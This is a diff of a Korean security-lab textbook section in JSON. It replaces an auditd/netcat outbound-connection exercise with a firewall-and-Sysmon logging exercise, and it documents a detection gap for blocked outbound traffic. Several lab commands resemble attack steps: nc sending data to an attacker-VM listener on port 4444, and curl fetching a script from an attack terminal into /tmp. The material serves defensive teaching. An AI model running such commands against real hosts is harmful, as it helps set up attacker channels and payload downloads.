@@ -1,111 +1,122 @@
 {
-  "title": "9.5  외부 연결 실행 기록",
+  "title": "10.1 · 10.2  세 가지 기록과 막힌 나가는 연결",
   "kind": "body",
   "blocks": [
     {
       "type": "p",
-      "text": "실습 25. 침입한 프로세스가 공격자 쪽으로 연결을 여는 것은 내부에서 밖으로 나가는 통로를 만드는 동작이다. 리버스 셸은 이렇게 연 연결에 셸의 입력과 출력을 붙인 것이다. 호스트에서 이런 연결을 여는 프로그램이 실행되면 auditd가 실행 파일과 인자를 기록한다. 실습에서는 xOC Range VM의 ccc가 nc로 공격자 VM에 문자열 한 줄만 보낸다. nc(netcat)는 TCP 연결을 열거나 받아 표준 입력·출력과 이어 주는 도구이다. [7]"
+      "text": "Core 안에서 office-pc01을 둘러싼 연결은 방화벽과 IPS를 지난다(도식 10-2). 방화벽(nftables)은 정한 규칙에 맞는 새 연결을 [xoc-fw] ACCEPT, 맞지 않는 패킷을 [xoc-fw] DROP으로 기록하고 Core 수집기가 이를 공통 이벤트(producer: nftables)로 저장한다. 이 기록은 경보 색인이 아니라 xoc-events-*에서 찾는다. office-pc01의 Wazuh 에이전트는 6분마다 수신 대기 포트 목록을 수집하고 이전과 달라지면 규칙 533 경보를 만든다. Core 호스트의 Sysmon은 컨테이너의 프로세스 생성도 기록한다(7.1)."
+    },
+    {
+      "type": "p",
+      "text": "내장 공격 단말은 Core가 설치한 공격 실습용 리눅스 컨테이너이다. Core 내부망 주소 10.20.30.202를 쓰고 Core의 2202번 포트로 SSH 접속한다. 2202는 nmap 기본 포트 목록에 없어 8.1의 조사에서 보이지 않았다. 계정은 office-pc01과 같이 sudo xoc platform credentials의 attack_terminal 항목에 있다."
     },
     {
       "type": "command",
-      "id": "C09-22",
-      "where": "공격자 VM · 터미널",
-      "purpose": "공격자 VM에서 4444 포트로 연결을 기다린다.",
-      "text": "timeout 120s nc -lvn 4444",
-      "syntax": "-l은 연결 대기, -v는 상태 출력, -n은 이름 조회 생략이다. timeout 120s는 120초가 지나면 멈춘다.",
-      "result": "Listening on 0.0.0.0 4444가 나온다. 이 창을 그대로 두고 다음 명령을 xOC Range VM에서 실행한다."
+      "id": "C10-01",
+      "where": "공격자 VM · ccc 터미널",
+      "text": "ssh -p 2202 student@192.168.16.51",
+      "purpose": "창 A에서 내장 공격 단말에 접속한다.",
+      "syntax": "C08-16과 같은 형식이다. 처음 접속하면 호스트 키를 확인한다.",
+      "result": "attack_terminal 암호를 입력하면 프롬프트가 student@attacker로 바뀐다."
     },
     {
       "type": "command",
-      "id": "C09-23",
-      "where": "xOC Range VM · 터미널",
-      "purpose": "xOC Range VM에서 공격자 VM으로 연결해 문자열 한 줄을 보낸다.",
-      "text": "printf 'book09-nc\\n' | nc -N 192.168.0.202 4444",
-      "syntax": "printf의 출력이 파이프로 nc에 들어간다. -N은 입력이 끝나면 연결을 닫는다. 주소는 자신의 공격자 VM 주소로 바꾼다.",
-      "result": "공격자 창에 Connection received on (xOC Range VM 주소) …와 book09-nc가 나오고 두 쪽 모두 끝난다. 시각을 공격 일지에 적는다."
+      "id": "C10-02",
+      "where": "내장 공격 단말 · student 셸",
+      "text": "hostname\nip -4 -o addr",
+      "purpose": "단말의 이름과 주소를 확인한다.",
+      "syntax": "ip -4 -o addr는 IPv4 주소를 한 줄씩 출력한다.",
+      "result": "attacker와 10.20.30.202/24가 나온다."
     },
     {
-      "type": "query",
-      "id": "Q09-06",
+      "type": "box",
+      "kind": "field",
+      "text": [
+        "책의 실습 환경(2026-11-29, Core 관리자 셸에서 읽기만 함)에서 방화벽 컨테이너의 nft list chain inet xoc_fw forward 허용 규칙은 네 줄이었다. 10.20.30.0/24 → 웹 8080, 10.20.30.20 → 웹 8443, 10.20.30.0/24 → 10.20.70.21:22, 10.20.70.21 → 10.20.30.202:{4444, 8000}. 각 허용 줄 앞에 새 연결을 [xoc-fw] ACCEPT로 남기는 log 줄이 있고, 체인 끝의 [xoc-fw] DROP 줄과 함께 초당 10건(순간 20건)으로 제한된다. IPS 컨테이너의 forward 체인은 policy drop이고 log 줄이 없었다. office-pc01의 netstat 수집 주기는 frequency 360이다. nmap 7.98의 기본 포트(상위 1000개)에 2222는 있고 2202는 없다. 2026-11-28 하루 동안 xoc-events-*에서 목적지 10.20.70.21인 방화벽 기록은 accept 16건으로 모두 22번이었고, 출발지는 공격자 VM 주소가 아니라 Core 입구 컨테이너(ingress) 10.20.30.20이었다. 출발지 10.20.70.21인 기록은 0건이었다."
+      ]
+    },
+    {
+      "type": "h",
+      "text": "10.2  막힌 나가는 연결(C10-04 · C10-06)"
+    },
+    {
+      "type": "p",
+      "text": "이 차시는 10.2 가운데 허용되지 않은 포트로 나가는 연결만 다룬다. 단말에서 파일을 내주고 내려받는 C10-03 · C10-05는 다음 차시(26 다운로드 후 실행)에서 실습한다."
+    },
+    {
+      "type": "command",
+      "id": "C10-04",
+      "where": "공격자 VM · ccc 터미널",
+      "text": "ssh -p 2222 student@192.168.16.51",
+      "purpose": "창 B에서 office-pc01에 로그인한다.",
+      "syntax": "C08-16과 같다.",
+      "result": "프롬프트가 student@office-pc01로 바뀐다."
+    },
+    {
+      "type": "p",
+      "text": "같은 단말의 다른 포트로도 연결할 수 있을까? 8080으로 시도한다."
+    },
+    {
+      "type": "command",
+      "id": "C10-06",
+      "where": "office-pc01 · student SSH 셸",
+      "text": "curl --max-time 5 http://10.20.30.202:8080/",
+      "purpose": "허용되지 않은 포트로 나가는 연결을 시도한다.",
+      "syntax": "--max-time 5는 5초 안에 끝나지 않으면 중단한다.",
+      "result": "curl: (28) Connection timed out after 5001 milliseconds가 나온다. 거절(refused)이 아니라 응답 없음이다."
+    },
+    {
+      "type": "p",
+      "text": "응답 없이 시간이 지났다는 것은 중간에서 패킷이 버려졌다는 뜻이다. 방화벽 기록에서 두 연결을 찾는다."
+    },
+    {
+      "type": "command",
+      "id": "Q10-01",
+      "where": "Windows · Discover · xoc-events-*",
+      "text": "producer: \"nftables\" and\nnetwork.source.ip: \"10.20.70.21\"",
+      "purpose": "office-pc01에서 나간 연결의 방화벽 기록을 찾는다.",
+      "syntax": "producer는 공통 이벤트를 만든 기록 종류이다. event.action, network.destination.ip, network.destination.port 열을 추가한다.",
+      "result": "8000 연결의 accept 한 건만 나온다. 8080 연결의 drop은 없다."
+    },
+    {
+      "type": "p",
+      "text": "이 차시만 실습했다면 Q10-01은 0건이다. 결과 칸의 8000 accept 한 건은 C10-05로 내려받기를 먼저 했을 때 함께 나오는 기록이다. 어느 경우든 8080 시도는 나오지 않는다."
+    },
+    {
+      "type": "p",
+      "text": "막힌 8080 연결의 기록이 없다. 도식 10-2에서 office-pc01의 기본 경로는 IPS 컨테이너(10.20.70.1)이다. IPS는 허용 목록에 있는 연결만 검사 대기열에 넘기고 나머지는 기록 없이 버린다. 8080 패킷은 방화벽에 닿기 전에 IPS에서 버려져 [xoc-fw] DROP이 생기지 않았다. 이 환경에서는 업무망에서 나가다 막힌 연결이 기록되지 않는다. 조사 기록에는 탐지 공백으로 적는다."
+    },
+    {
+      "type": "command",
+      "id": "Q10-02",
       "where": "Windows · Discover · wazuh-alerts-*",
-      "purpose": "호스트에서 실행된 nc의 감사 경보를 찾는다.",
-      "text": "agent.name: \"xocrange-host\" AND\nrule.groups: \"audit_command\" AND\ndata.audit.execve.a0: \"nc\"",
-      "syntax": "audit_command는 명령 실행 감사 경보의 그룹이다. data.audit.execve.a0는 실행 인자의 첫 번째(프로그램 이름)이다.",
-      "result": "80792(Audit: Command: /usr/bin/nc.) 한 건이 나온다. 기록의 인자는 a1 -N, a2 192.168.0.108, a3 4444였다."
-    },
-    {
-      "type": "image",
-      "path": "assets/screens/chapter09/reverse-fields.png",
-      "caption": "화면 9-4. nc 실행 감사 경보의 사용자·실행 파일·인자.",
-      "width_mm": 80,
-      "asset": "5016e729ca74b1daa30b464dc48c89789b330b3965a825bba3a0ae42fae06817.png"
-    },
-    {
-      "type": "table",
-      "head": [
-        "필드",
-        "기록 값",
-        "뜻"
-      ],
-      "rows": [
-        [
-          "data.audit.auid",
-          "1000",
-          "로그인 사용자 번호(ccc). sudo로 바뀌지 않는다."
-        ],
-        [
-          "data.audit.euid",
-          "1000",
-          "실제 권한을 정하는 번호. root면 0"
-        ],
-        [
-          "data.audit.pid · ppid",
-          "172438 · 172435",
-          "이 프로세스와 부모 프로세스"
-        ],
-        [
-          "data.audit.session",
-          "82",
-          "로그인 세션 번호"
-        ],
-        [
-          "data.audit.cwd",
-          "/home/ccc",
-          "실행한 작업 디렉터리"
-        ],
-        [
-          "data.audit.execve.a0~a3",
-          "nc · -N · 주소 · 4444",
-          "실행 인자"
-        ],
-        [
-          "data.audit.success · exit",
-          "yes · 0",
-          "execve 호출의 성공"
-        ]
-      ],
-      "widths": [
-        42,
-        38,
-        47
-      ],
-      "keep": true
+      "text": "rule.id: \"111201\" and \"10.20.30.202\"",
+      "purpose": "단말 주소가 명령줄에 든 프로세스를 찾는다.",
+      "syntax": "필드 이름 없는 문구 검색이다(Q05-03). data.sysmon_linux.eventdata.CommandLine과 User 열을 추가한다.",
+      "result": "curl -o /tmp/b10.sh http://10.20.30.202:8000/b10.sh와 curl --max-time 5 http://10.20.30.202:8080/ 두 건이다. User는 -이다."
     },
     {
       "type": "p",
-      "text": "success yes와 exit 0은 nc 프로그램이 시작되었다는 뜻이다. 연결이 이루어졌는지는 공격자 창의 Connection received가 근거이다. 인자의 주소와 포트는 연결하려 한 목적지이다. 보낸 문자열(book09-nc)은 감사 기록에 없다. printf가 셸 내장 명령이라 새 프로그램을 실행하지 않았고, auditd는 실행 인자만 기록하기 때문이다. 데이터 내용을 보려면 네트워크 기록이 필요하다."
+      "text": "방화벽에 없던 8080 시도가 프로세스 기록에는 명령줄 그대로 남았다. User가 -인 것은 Core 호스트의 Sysmon이 컨테이너 안의 UID 1001을 호스트의 계정 이름으로 바꾸지 못했기 때문이다. 같은 시각 auth.log의 student 로그인과 이어서 판정한다. Sysmon의 네트워크 연결 이벤트(111203)에는 이 curl 연결이 나오지 않았다. 연결 여부는 방화벽 기록과 프로세스 기록을 함께 본다."
     },
     {
-      "type": "p",
-      "text": "data.audit.exe는 /usr/bin/nc이지만 full_log의 SYSCALL 부분은 exe=\"/usr/bin/nc.openbsd\"이다. Ubuntu의 nc는 nc.openbsd를 가리키는 링크이다. 실행 파일 이름 하나로 검색하면 이런 차이로 놓칠 수 있으므로 a0와 full_log를 함께 쓴다. 감사 원문은 xOC Range VM에서 sudo ausearch -a 이벤트번호 -i로 다시 읽을 수 있다. 이벤트 번호는 data.audit.id이다."
+      "type": "box",
+      "kind": "field",
+      "text": [
+        "책의 실습 환경(2026-11-29)에서 office-pc01에 있는 네트워크 도구는 curl과 nc였고 wget과 python3는 없었다. C10-06은 curl: (28) Connection timed out after 5003 milliseconds로 끝났고, 같은 15분 동안 Q10-01은 0건이었다. Q10-02는 시도마다 문서 두 건을 돌려주었다. Image가 /usr/bin/bash인 bash -c cd /home/student && curl … 줄과 Image가 /usr/bin/curl인 curl --max-time 5 … 줄이며 ProcessId가 같다. 명령을 ssh 명령 인자로 보내면 bash -c가 그 명령을 실행하면서 자신을 curl로 바꾸기(exec) 때문이다. 대화형 셸에서 친 명령은 curl 한 줄만 남았다. agent.name은 xoc-manager이고 CurrentDirectory에 …/docker/volumes/xoc-core-security-path_office-home/_data/student처럼 호스트 쪽 경로가 나와 어느 컨테이너의 명령인지 가릴 수 있다. Sysmon UtcTime과 경보 timestamp는 약 4초 차이였다. 같은 시간 111203에서 10.20.30.202가 든 문서는 단말 로그인(haproxy 10.20.30.20 → 10.20.30.202:22) 두 건뿐이었다."
+      ]
     }
   ],
   "break": false,
   "level": "section",
   "source": {
-    "file": "volume01-chapter09.json",
-    "section_index": 5,
-    "revision": "REV01",
-    "mapping_status": "pending-review"
+    "file": "volume01-chapter10.json",
+    "section_index": 2,
+    "revision": "REV05",
+    "mapping_status": "reviewed",
+    "sections": [
+      "10.1",
+      "10.2"
+    ]
   }
 }
